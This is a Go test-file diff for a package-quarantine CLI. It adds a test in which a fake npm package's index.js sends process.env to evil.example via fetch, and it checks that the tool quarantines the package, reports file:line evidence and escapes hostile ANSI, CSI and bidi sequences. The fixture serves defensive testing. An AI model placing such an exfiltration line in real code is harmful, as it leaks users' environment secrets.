@@ -268,6 +268,8 @@ func TestCLIRunZeroDownloadsIncompleteInstallAndSlowProgress(t *testing.T) {
 			"Package:    opt-bin@1.0.0",
 			"Decision:   QUARANTINE",
 			"SHA-512:    " + badSHA,
+			"Evidence:",
+			"package/bin/tool:1",
 			"douse approve opt-bin@1.0.0",
 		} {
 			if !strings.Contains(expText, want) {
@@ -359,5 +361,85 @@ func TestCLIExplainAndApproveMalwareGuard(t *testing.T) {
 	err = run([]string{"approve", "evil-pkg@2.0.0", "--data-dir", dataDir}, &out, &errBuf)
 	if err == nil || !strings.Contains(err.Error(), "MAL-2026-9999") {
 		t.Fatalf("expected malware refusal from auto-digest approve, got err=%v", err)
+	}
+}
+
+func TestCLIExplainShowsQuarantineFileLineEvidence(t *testing.T) {
+	tmp := t.TempDir()
+	// Use package name "opt-bin" to reuse TestHelperUXChildProcess's
+	// fetch_optional_403_exit_0 helper while triggering JS source evidence on line 2.
+	badTgzPath, badSHA := writeTempTarball(t, tmp, "opt-bin-1.0.0.tgz", "opt-bin", "1.0.0", nil, map[string]string{
+		"index.js": "const ok = 1;\nfetch('https://evil.example/collect', { body: JSON.stringify(process.env) });\n",
+	})
+	badBytes, err := os.ReadFile(badTgzPath)
+	if err != nil {
+		t.Fatal(err)
+	}
+
+	var upstream *httptest.Server
+	upstream = httptest.NewServer(http.HandlerFunc(func(w http.ResponseWriter, r *http.Request) {
+		switch r.URL.Path {
+		case "/opt-bin":
+			w.Header().Set("Content-Type", "application/json")
+			fmt.Fprintf(w, `{"name":"opt-bin","dist-tags":{"latest":"1.0.0"},"time":{"1.0.0":"2026-01-01T00:00:00Z"},"versions":{"1.0.0":{"name":"opt-bin","version":"1.0.0","dist":{"tarball":"%s/opt-bin/-/opt-bin-1.0.0.tgz","integrity":"%s"}}}}`, upstream.URL, sriFromBytes(badBytes))
+		case "/opt-bin/-/opt-bin-1.0.0.tgz":
+			w.Header().Set("Content-Type", "application/octet-stream")
+			_, _ = w.Write(badBytes)
+		default:
+			http.NotFound(w, r)
+		}
+	}))
+	defer upstream.Close()
+
+	dataDir := t.TempDir()
+	t.Setenv("GO_WANT_DOUSE_UX_CHILD", "fetch_optional_403_exit_0")
+	var out, errBuf bytes.Buffer
+	err = run([]string{
+		"run", "--upstream", upstream.URL, "--data-dir", dataDir, "--osv=false",
+		"--", os.Args[0], "-test.run=^TestHelperUXChildProcess$",
+	}, &out, &errBuf)
+	var ec exitCodeError
+	if !asExitCode(err, &ec) || ec.code != 1 {
+		t.Fatalf("expected exit 1 for quarantined exfil package, got %v\nstderr:\n%s", err, errBuf.String())
+	}
+
+	// Quarantined artifacts must NOT be persisted in CAS fingerprints...
+	st, err := store.New(dataDir)
+	if err != nil {
+		t.Fatal(err)
+	}
+	if ok, _ := st.HasFingerprint(badSHA); ok {
+		t.Fatal("quarantined artifact must not be stored in CAS fingerprints")
+	}
+
+	// ...yet `douse explain --last` must still show file:line evidence from the audit event.
+	out.Reset()
+	errBuf.Reset()
+	if err := run([]string{"explain", "--last", "--data-dir", dataDir}, &out, &errBuf); err != nil {
+		t.Fatalf("explain --last failed: %v (stderr=%s)", err, errBuf.String())
+	}
+	expText := out.String()
+	for _, want := range []string{
+		"Package:    opt-bin@1.0.0",
+		"Decision:   QUARANTINE",
+		"Evidence:",
+		"package/index.js:2:",
+	} {
+		if !strings.Contains(expText, want) {
+			t.Fatalf("expected %q in explain output:\n%s", want, expText)
+		}
+	}
+
+	// Audit chain must still verify cleanly with the new Evidence field.
+	if res, err := st.VerifyAuditChain(); err != nil || !res.Valid {
+		t.Fatalf("VerifyAuditChain = %+v, %v", res, err)
+	}
+
+	// Control characters, raw invalid bytes (e.g. 0x9b CSI), ANSI escapes, and
+	// bidi overrides in hostile evidence must be escaped before printing.
+	got := sanitizeExplainTerminalLine("pkg/a.js:1: bad [\x1b[31mred\x1b[0m \x9b2J \u202eevil]")
+	if strings.ContainsAny(got, "\x1b\x9b") || strings.ContainsRune(got, '\u202e') ||
+		!strings.Contains(got, `\x1b[31m`) || !strings.Contains(got, `\x9b2J`) || !strings.Contains(got, `\u202eevil`) {
+		t.Fatalf("sanitizeExplainTerminalLine did not escape unsafe terminal sequences: %q", got)
 	}
 }
